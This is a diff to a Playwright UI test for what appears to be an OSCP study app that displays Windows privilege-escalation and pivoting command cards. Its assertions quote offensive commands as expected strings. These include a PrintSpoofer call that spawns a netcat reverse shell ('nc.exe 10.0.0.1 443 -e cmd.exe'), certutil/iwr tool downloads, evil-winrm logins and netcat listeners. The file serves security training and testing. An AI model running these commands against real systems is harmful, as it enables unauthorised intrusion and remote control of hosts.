@@ -49,7 +49,7 @@ with atlas(960, 1200) as (page, js, qsa, texts, attrs, errors):
     js("localStorage.removeItem('oscp-atlas-access');rememberCollapse('v3-sa-postwin',false);renderAll()"); page.wait_for_timeout(600)
     P = '.task-card[data-id="v3-sa-postwin"]'
     chips = js("return [...document.querySelectorAll('" + P + " .access-bar:not(.shell-bar) .access-chip')].map(c=>c.textContent)")
-    chk('the post-ex card asks how you are admin here', chips == ['show both', 'Creds only (from Kali)', 'A shell on the box'], str(chips))
+    chk('the post-ex card asks how you are admin here', chips == ['show all', 'Creds only (from Kali)', 'RDP session on the box', 'A shell on the box'], str(chips))
     chk('and which shell you have', js("return !!document.querySelector('" + P + " .shell-bar')"))
     def view(route, shell):
         js("setAccessChoice('v3-sa-postwin',arguments[0][0]);setShellChoice(arguments[0][1]);renderAll()", [route, shell]); page.wait_for_timeout(600)
@@ -201,10 +201,10 @@ with atlas(960, 1200) as (page, js, qsa, texts, attrs, errors):
     nums = [n for n, _ in prim]
     chk('evil-winrm primaries are numbered 1..N with no gaps', nums == [str(k) for k in range(1, len(nums) + 1)], str(nums))
     cmds = [c for _, c in prim]
-    chk('the evil-winrm route reads proxy, http, connect, iwr, kill, start, check, autoroute, verify',
+    chk('the evil-winrm route reads proxy, http, connect, iwr, file check, kill, start, check, autoroute, verify',
         cmds[0].startswith('sudo ligolo-proxy') and 'http.server 8081' in cmds[1] and cmds[2].startswith('evil-winrm')
-        and cmds[3].startswith('iwr') and 'Stop-Process' in cmds[4] and cmds[5].startswith('Start-Process')
-        and cmds[6] == 'Get-Process agent' and cmds[7] == 'autoroute' and cmds[8].startswith('nmap'), str([c[:30] for c in cmds]))
+        and cmds[3].startswith('iwr') and cmds[4] == 'cmd /c "dir C:\\Windows\\Temp\\agent.exe"' and 'Stop-Process' in cmds[5] and cmds[6].startswith('Start-Process')
+        and cmds[7] == 'Get-Process agent' and cmds[8] == 'autoroute' and cmds[9].startswith('nmap'), str([c[:30] for c in cmds]))
     chk('no other route leaks into the evil-winrm view',
         not any(c.startswith(('certutil', 'smbclient', 'scp ', 'impacket-wmiexec', 'taskkill')) for c in cmds), str([c[:20] for c in cmds]))
     heads = js("return [...document.querySelectorAll('" + C + " .wf-section')].map(h=>h.textContent)")
@@ -363,10 +363,44 @@ with atlas(960, 1200) as (page, js, qsa, texts, attrs, errors):
     js("setAccessChoice('v3-sa-39','RDP');renderAll()"); page.wait_for_timeout(600)
     v = pview()
     chk('RDP: tsclient copies replace the downloads, ps.exe -i -c cmd is the run step, no listener',
-        any('tsclient' in c for c in v['steps']) and not any(c.startswith('certutil') for c in v['all'])
+        any('tsclient' in c for c in v['steps']) and not any(c.startswith('certutil') for c in v['steps'])
         and 'C:\\Windows\\Temp\\ps.exe -i -c cmd' in v['steps'] and not any('nc -lvnp' in c for c in v['all']), str(v['steps']))
     chk('no bare "nc -lvnp 443" left anywhere - every 443 listener runs as root with rlwrap',
         not js("return JSON.stringify(data).match(/(^|[^ a-z])nc -lvnp 443/)"))
+    js("localStorage.removeItem('oscp-atlas-access');state.workspaces[0].access='';save();fields()")
+
+    # ── RDP upload pass: Remmina first, xfreerdp and HTTP as fallbacks, file check before running ──
+    js("""localStorage.removeItem('oscp-atlas-access');state.active=0;state.workspaces[0].access='rdp';save();fields();
+          setPhase('Standalone: Windows Privilege Escalation');rememberCollapse('v3-sa-37',false);rememberCollapse('v3-sa-39',false);renderAll()""")
+    page.wait_for_timeout(700)
+    def rv(cid):
+        return js("""const c=document.querySelector('.task-card[data-id="'+arguments[0]+'"]');
+          return {on:[...c.querySelectorAll('.access-chip.on')].map(e=>e.textContent),
+            steps:[...c.querySelectorAll('.cmd-list > .cmd-block')].filter(b=>!b.classList.contains('access-hide')).map(b=>b.querySelector('code.cmd-code').textContent),
+            fold:[...c.querySelectorAll('.fallback-wrap .cmd-block')].filter(b=>!b.classList.contains('access-hide')).map(b=>[b.querySelector('code.cmd-code').textContent,(b.querySelector('.fallback-when')||{}).textContent||''])}""", cid)
+    w = rv('v3-sa-37')
+    chk('WinPEAS card on an RDP box: Remmina, then the tsclient copy, then the file check, then the run',
+        w['on'] == ['RDP'] and w['steps'][1] == 'remmina -n' and w['steps'][2] == 'copy \\\\tsclient\\evil\\winPEASx64.exe C:\\Windows\\Temp\\wp.exe'
+        and w['steps'][3] == 'cmd /c "dir C:\\Windows\\Temp\\wp.exe"' and w['steps'][4].startswith('start /b'), str(w['steps'][:6]))
+    chk('xfreerdp3 folds under Remmina, certutil and iwr fold under the copy with the share-name note',
+        any(c.startswith('xfreerdp3') and 'Remmina is not set up' in t for c, t in w['fold'])
+        and any(c.startswith('certutil') and "dir \\\\tsclient shows the share name if it isn't evil" in t for c, t in w['fold'])
+        and any(c.startswith('powershell -c "iwr') for c, _ in w['fold']), str(w['fold'][:4]))
+    chk('no HTTP-route certutil leaks into the RDP view as a primary', not any(c.startswith('certutil') for c in w['steps']))
+    chk('the sectioned card still shows its install warning', 'Not in stock Kali' in js("return document.querySelector('.task-card[data-id=\"v3-sa-37\"] .cmd-list').textContent"))
+    p = rv('v3-sa-39')
+    chk('Potato card on RDP: Remmina primary, copies, a ps/gp file check before ps.exe -i',
+        p['on'] == ['RDP'] and 'remmina -n' in p['steps'] and p['steps'].index('cmd /c "dir C:\\Windows\\Temp\\ps.exe C:\\Windows\\Temp\\gp.exe"') < p['steps'].index('C:\\Windows\\Temp\\ps.exe -i -c cmd'), str(p['steps']))
+    js("setAccessChoice('v3-sa-39','evil-winrm');renderAll()"); page.wait_for_timeout(500)
+    p = rv('v3-sa-39')
+    chk('Potato card on evil-winrm: the nc.exe check sits right before PrintSpoofer',
+        p['steps'][p['steps'].index('C:\\Windows\\Temp\\ps.exe -c "C:\\Windows\\Temp\\nc.exe 10.0.0.1 443 -e cmd.exe"') - 1].startswith('cmd /c "dir C:\\Windows\\Temp\\nc.exe'), str(p['steps']))
+    bad = js("""const T=/certutil -urlcache|iwr |Invoke-WebRequest|tsclient/;
+      return data.filter(i=>['v3-sa-37','v3-sa-39','v3-sa-42c','v3-sa-42d','v3-ad-1','v3-shell-2','v4-ad-lowpriv','v3-sa-postwin','v3-sa-postwin-standalone','v3-pivot-0'].includes(i.id))
+        .filter(i=>{const L=(i.commands||[]).concat(i.alternatives||[]);
+          const rdp=L.filter(c=>/RDP/.test(c.route||''));
+          return !(rdp.some(c=>c.cmd==='remmina -n')&&rdp.some(c=>c.cmd.startsWith('xfreerdp3'))&&rdp.some(c=>c.cmd.startsWith('copy \\\\\\\\tsclient'))&&rdp.some(c=>c.cmd.startsWith('certutil'))&&L.some(c=>c.cmd.startsWith('cmd /c "dir C:')))}).map(i=>i.id)""")
+    chk('every tool-transfer card has the full RDP route and a file check', bad == [], str(bad))
     js("localStorage.removeItem('oscp-atlas-access');state.workspaces[0].access='';save();fields()")
 
     chk('no JS errors', not errors, str(errors))
